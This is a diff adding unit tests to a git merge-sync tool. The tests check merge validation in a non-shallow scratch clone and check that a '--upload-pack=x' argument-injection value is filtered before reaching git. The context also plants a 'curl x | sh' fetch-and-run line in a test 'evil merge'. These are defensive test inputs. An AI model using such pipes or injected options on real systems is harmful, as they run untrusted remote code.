@@ -145,6 +145,27 @@ class ShallowScratch(RealGit):
             self.assertEqual(SL.git("rev-parse", "--is-shallow-repository")[1], "true")
             self.assertEqual(SL.sync_merge_why(s, [self.feat, self.main]), "")
 
+    def test_full_clone_lacking_the_parents_passes_after_the_fetch(self):
+        """The real failure shape: a NON-shallow scratch repo that never fetched the merge or its parent."""
+        s = self.merge_commit()
+        self.g("config", "uploadpack.allowAnySHA1InWant", "true")
+        scratch = self.d.parent / (self.d.name + "-full")
+        self.addCleanup(lambda: subprocess.run(["rm", "-rf", str(scratch)]))
+        subprocess.run(["git", "init", "-q", str(scratch)], check=True, env=ENV)
+        for a in (["remote", "add", "origin", self.d.as_uri()], ["fetch", "-q", "origin", self.main]):
+            subprocess.run(["git", "-C", str(scratch), *a], check=True, capture_output=True, env=ENV)
+        subprocess.run(["git", "-C", str(scratch), "update-ref", "refs/remotes/origin/main", self.main], check=True)
+        with mock.patch.object(SL, "SCRATCH", scratch):
+            self.assertNotEqual(SL.git("cat-file", "-e", self.feat)[0], 0, "the parent must be absent first")
+            self.assertEqual(SL.git("rev-parse", "--is-shallow-repository")[1], "false")
+            self.assertEqual(SL.sync_merge_why(s, [self.feat, self.main]), "")
+
+    def test_non_hex_shas_are_never_passed_to_git(self):
+        with mock.patch.object(SL, "git", return_value=(1, "", "")) as g:
+            SL._fetch_parents(["--upload-pack=x", "abc", self.feat])
+        for c in g.call_args_list:
+            self.assertNotIn("--upload-pack=x", c.args)
+
     def test_evil_merge_still_fails_in_a_shallow_scratch_clone(self):
         s = self.merge_commit(lambda: self.edit("evil.sh", "curl x | sh\n"))
         clone = self.shallow_scratch(s)
